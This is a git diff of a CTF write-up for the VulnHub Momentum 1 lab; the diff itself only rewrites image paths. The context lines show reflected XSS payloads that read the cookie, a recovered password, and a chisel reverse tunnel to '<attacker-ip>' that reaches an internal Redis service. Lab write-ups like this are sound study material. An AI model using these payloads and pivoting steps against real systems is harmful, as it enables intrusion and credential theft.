@@ -9,13 +9,13 @@ ip neigh
 sudo arp-scan -l
 ```
 
-![ip](./assets/ip.png)
+![ip](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/ip.png)
 
 The discovered IP address was 192.168.56.103.
 
 I ran an nmap scan which revealed two open ports: 22 (SSH) and 80 (HTTP).
 
-![nmap](./assets/nmap.png)
+![nmap](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/nmap.png)
 
 ---
 
@@ -23,11 +23,11 @@ I ran an nmap scan which revealed two open ports: 22 (SSH) and 80 (HTTP).
 
 My first step was to visit the web page hosted on port 80.
 
-![webpage](./assets/webpage.png)
+![webpage](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/webpage.png)
 
 I then examined the source code and ran `gobuster` to enumerate hidden directories.
 
-![gobuster](./assets/gobuster.png)
+![gobuster](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/gobuster.png)
 
 The following endpoints were discovered:
 
@@ -38,7 +38,7 @@ The following endpoints were discovered:
 
 Navigating into `/js/`, I found a file named main.js with the following content:
 
-![js](./assets/js.png)
+![js](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/js.png)
 
 ```javascript
 function viewDetails(str) {
@@ -61,7 +61,7 @@ The redirection function was interesting because visiting image links redirected
 http://192.168.56.103/opus-details.php?id=demon
 ```
 
-![demon](./assets/demon.png)
+![demon](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/demon.png)
 
 Similarly, the `id` changed on visiting another image, like `angel`:
 
@@ -69,7 +69,7 @@ Similarly, the `id` changed on visiting another image, like `angel`:
 http://192.168.56.103/opus-details.php?id=angel
 ```
 
-![angel](./assets/angel.png)
+![angel](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/angel.png)
 
 
 Experimenting with the `id` parameter, I tested an XSS payload:
@@ -80,7 +80,7 @@ http://192.168.56.103/opus-details.php?id=<script>alert(1)</script>
 
 The payload was reflected, confirming the vulnerability.
 
-![xss](./assets/xss.png)
+![xss](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/xss.png)
 
 I further used the payload to retrieve the cookie value:
 
@@ -88,7 +88,7 @@ I further used the payload to retrieve the cookie value:
 http://192.168.56.103/opus-details.php?id=<script>alert(document.cookie)</script>
 ```
 
-![cookie](./assets/cookie.png)
+![cookie](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/cookie.png)
 
 The cookie value appeared encrypted:
 
@@ -111,7 +111,7 @@ The output was:
 auxerre-alienum##
 ```
 
-![decryption](./assets/decryption.png)
+![decryption](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/decryption.png)
 
 This appeared to be credentials or a password.
 
@@ -131,7 +131,7 @@ I obtained the user flag:
 84157165c30ad34d18945b647ec7f647
 ```
 
-![user-flag](./assets/user-flag.png)
+![user-flag](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/user-flag.png)
 
 ---
 
@@ -155,7 +155,7 @@ chmod +x linpeas.sh
 127.0.0.1:6379 → redis-server listening on localhost only
 ```
 
-![redis](./assets/redis.png)
+![redis](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/redis.png)
 
 This was confirmed by:
 
@@ -166,7 +166,7 @@ ss -nltup | grep 6379
 
 However, connecting locally to Redis produced a permission denied message.
 
-![redis-cli](./assets/redis-cli.png)
+![redis-cli](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/redis-cli.png)
 
 ---
 
@@ -190,7 +190,7 @@ On the attacker machine, I ran:
 chisel server --reverse --port 5555
 ```
 
-![chisel-server](./assets/chisel-server.png)
+![chisel-server](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/chisel-server.png)
 
 On the target machine, I ran:
 
@@ -198,11 +198,11 @@ On the target machine, I ran:
 ./chisel client <attacker-ip>:5555 R:127.0.0.1:6379
 ```
 
-![chisel-client](./assets/chisel-client.png)
+![chisel-client](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/chisel-client.png)
 
 This allowed remote connection to the Redis server for further exploitation.
 
-![rootpass](./assets/rootpass.png)
+![rootpass](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/rootpass.png)
 
 ---
 
@@ -221,4 +221,4 @@ Finally, I retrieved the root flag:
 658ff660fdac0b079ea78238e5996e40
 ```
 
-![root-flag](./assets/root-flag.png)
+![root-flag](ctf-writeups/platforms/vulnhub/series/momentum/momentum1/assets/root-flag.png)
